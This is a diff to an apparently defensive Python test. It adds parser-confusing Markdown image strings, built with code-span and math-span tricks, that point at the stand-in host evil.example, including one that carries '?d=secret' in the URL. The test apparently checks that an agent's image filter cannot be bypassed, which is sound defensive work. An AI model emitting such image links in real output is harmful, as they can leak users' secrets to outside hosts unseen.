@@ -237,7 +237,11 @@ class AgentTest(BlackBoxTest):
                f"![x]({url[:-1]})", img.replace("github.com", "evil.example"), img.replace(" />", ">"),
                img.replace(" />", ' onerror="x" />'), img.replace('alt="image"', 'alt="a>b"'),
                img.replace('width="240"', 'width="50%"'), img.upper(), f"<source src=//evil.example/x\n{img}",
-               f"<div\n![x](y.png)", f"<{img}script>"]
+               f"<div\n![x](y.png)", f"<{img}script>",
+               # A code or math span binds first, so the real target is the other one.
+               "![a`](x) `](https://evil.example/p.png)", "![`](x)`](//evil.example/p.png?d=secret)",
+               "![a``](b.png)``](https://evil.example/x.png)", f"![a`]({url})`](https://evil.example/x.png)",
+               "![a$](b.png)$](https://evil.example/x.png)", img.replace('alt="image"', 'alt="a`b"')]
         # The project default: the test config's `one-sentence` rule would refuse any added image.
         (self.repo / ".factory" / "dod" / "intent.md").write_text("- [auto] file-exists intent.md\n")
         self.tar()
